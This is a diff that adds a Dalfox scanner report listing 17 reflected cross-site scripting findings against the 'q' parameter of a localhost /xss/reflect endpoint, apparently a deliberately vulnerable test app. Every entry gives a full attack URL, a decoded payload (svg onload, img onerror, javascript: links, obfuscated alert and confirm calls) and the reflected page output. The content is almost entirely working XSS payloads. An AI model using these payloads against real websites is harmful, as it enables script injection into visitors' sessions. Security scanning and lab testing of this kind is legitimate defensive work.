@@ -1,0 +1,156 @@
+Dalfox
+==================================================
+
+ #1
+: V
+URL: http://localhost:8888/xss/reflect?in=&q=test%27%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+: q
+Payload: '><img/src/onerror=.1|alert`` class=dalfox>
+: High
+: 1 line:  >搜索结果：test'><img/src/onerror=.1|alert`` class=dalfox></h2><form method
+--------------------------------------------------
+
+ #2
+: V
+URL: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+: q
+Payload: "><svg/class="dalfox"onLoad=alert(1)>
+: High
+: 1 line:  >搜索结果：test"><svg/class="dalfox"onLoad=alert(1)></h2><form method='GET'
+--------------------------------------------------
+
+ #3
+: V
+URL: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+: q
+Payload: "><svg/class="dalfox"onLoad=alert(1)>
+: High
+: 1 line:  >搜索结果：test"><svg/class="dalfox"onLoad=alert(1)></h2><form method='GET'
+--------------------------------------------------
+
+ #4
+: R
+URL: http://localhost:8888/xss/reflect?q=test%22%3Easd&test=
+: q
+Payload: ">asd
+: Medium
+: 1 line:  >搜索结果：test">asd</h2><form method='GET' action='/xss/reflect'><input na
+--------------------------------------------------
+
+ #5
+: R
+URL: http://localhost:8888/xss/reflect?q=test%22%3E%3Cd3%22%3C%22%2Fonclick%3D%22%3E%5Bconfirm%60%60%5D%22%3C%22%3Ez&test=
+: q
+Payload: "><d3"<"/onclick=">[confirm``]"<">z
+: Medium
+: 1 line:  >搜索结果：test"><d3"<"/onclick=">[confirm``]"<">z</h2><form method='GET' a
+--------------------------------------------------
+
+ #6
+: R
+URL: http://localhost:8888/xss/reflect?q=test%27%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E&test=
+: q
+Payload: '"><img/src/onerror=.1|alert``>
+: Medium
+: 1 line:  >搜索结果：test'"><img/src/onerror=.1|alert``></h2><form method='GET' actio
+--------------------------------------------------
+
+ #7
+: V
+URL: http://localhost:8888/xss/reflect?q=test%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E&test=
+: q
+Payload: "><SvG/onload=alert(1) id=dalfox>
+: High
+: 1 line:  >搜索结果：test"><SvG/onload=alert(1) id=dalfox></h2><form method='GET' act
+--------------------------------------------------
+
+ #8
+: V
+URL: http://localhost:8888/xss/reflect?q=test%27%3E%3CsVg%2Fonload%3Dalert%281%29+id%3Ddalfox%3E&search=
+: q
+Payload: '><sVg/onload=alert(1) id=dalfox>
+: High
+: 1 line:  >搜索结果：test'><sVg/onload=alert(1) id=dalfox></h2><form method='GET' act
+--------------------------------------------------
+
+ #9
+: V
+URL: http://localhost:8888/xss/reflect?in=&q=test%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60+class%3Ddalfox%3E
+: q
+Payload: "><img/src/onerror=.1|alert`` class=dalfox>
+: High
+: 1 line:  >搜索结果：test"><img/src/onerror=.1|alert`` class=dalfox></h2><form method
+--------------------------------------------------
+
+ #10
+: V
+URL: http://localhost:8888/xss/reflect?input=&q=test%22%3E%3CSvG%2Fonload%3Dalert%281%29+id%3Ddalfox%3E
+: q
+Payload: "><SvG/onload=alert(1) id=dalfox>
+: High
+: 1 line:  >搜索结果：test"><SvG/onload=alert(1) id=dalfox></h2><form method='GET' act
+--------------------------------------------------
+
+ #11
+: R
+URL: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Ca+href%3D%22javascript%26colon%3Balert%281%29%22%3Eclick
+: q
+Payload: "><a href="javascript&colon;alert(1)">click
+: Medium
+: 1 line:  >搜索结果：test"><a href="javascript&colon;alert(1)">click</h2><form method
+--------------------------------------------------
+
+ #12
+: R
+URL: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Cimg%2Fsrc%2Fonerror%3D.1%7Calert%60%60%3E
+: q
+Payload: "><img/src/onerror=.1|alert``>
+: Medium
+: 1 line:  >搜索结果：test"><img/src/onerror=.1|alert``></h2><form method='GET' action
+--------------------------------------------------
+
+ #13
+: V
+URL: http://localhost:8888/xss/reflect?param=&q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E
+: q
+Payload: "><svg/class="dalfox"onLoad=alert(1)>
+: High
+: 1 line:  >搜索结果：test"><svg/class="dalfox"onLoad=alert(1)></h2><form method='GET'
+--------------------------------------------------
+
+ #14
+: V
+URL: http://localhost:8888/xss/reflect?q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E&test=
+: q
+Payload: "><svg/class="dalfox"onLoad=alert(1)>
+: High
+: 1 line:  >搜索结果：test"><svg/class="dalfox"onLoad=alert(1)></h2><form method='GET'
+--------------------------------------------------
+
+ #15
+: R
+URL: http://localhost:8888/xss/reflect?q=test%22%3E%3Ca+href%3Djavas%26%2399%3Bript%3Aalert%281%29%2Fclass%3Ddalfox%3Eclick&test=
+: q
+Payload: "><a href=javas&#99;ript:alert(1)/class=dalfox>click
+: Medium
+: 1 line:  >搜索结果：test"><a href=javas&#99;ript:alert(1)/class=dalfox>click</h2><fo
+--------------------------------------------------
+
+ #16
+: R
+URL: http://localhost:8888/xss/reflect?q=test%22%3E%3Cscript%2F%22%3Ca%22%2Fsrc%3Ddata%3A%3D%22.%3Ca%2C%5B%5D.some%28confirm%29%3E&search=
+: q
+Payload: "><script/"<a"/src=data:=".<a,[].some(confirm)>
+: Medium
+: 1 line:  >搜索结果：test"><script/"<a"/src=data:=".<a,[].some(confirm)></h2><form me
+--------------------------------------------------
+
+ #17
+: V
+URL: http://localhost:8888/xss/reflect?q=test%22%3E%3Csvg%2Fclass%3D%22dalfox%22onLoad%3Dalert%281%29%3E&search=
+: q
+Payload: "><svg/class="dalfox"onLoad=alert(1)>
+: High
+: 1 line:  >搜索结果：test"><svg/class="dalfox"onLoad=alert(1)></h2><form method='GET'
+--------------------------------------------------
+
